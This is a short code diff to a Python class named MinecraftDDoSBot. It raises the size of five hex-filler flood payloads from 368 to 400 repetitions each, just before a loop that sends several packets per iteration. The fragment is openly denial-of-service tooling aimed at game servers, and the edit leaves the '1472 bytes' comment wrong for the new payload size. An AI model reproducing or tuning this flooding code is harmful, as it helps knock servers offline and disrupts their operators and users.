@@ -206,11 +206,11 @@ class MinecraftDDoSBot:
                     
                     # Multiple hex payload variations
                     hex_payloads = [
-                        bytes.fromhex("DEADBEEF" * 368),  # 1472 bytes
-                        bytes.fromhex("C0DECAFE" * 368),
-                        bytes.fromhex("FACEB00C" * 368),
-                        bytes.fromhex("BAADF00D" * 368),
-                        bytes.fromhex("CAFEBABE" * 368)
+                        bytes.fromhex("DEADBEEF" * 400),  # 1472 bytes
+                        bytes.fromhex("C0DECAFE" * 400),
+                        bytes.fromhex("FACEB00C" * 400),
+                        bytes.fromhex("BAADF00D" * 400),
+                        bytes.fromhex("CAFEBABE" * 400)
                     ]
                     
                     # Send multiple packets per iteration
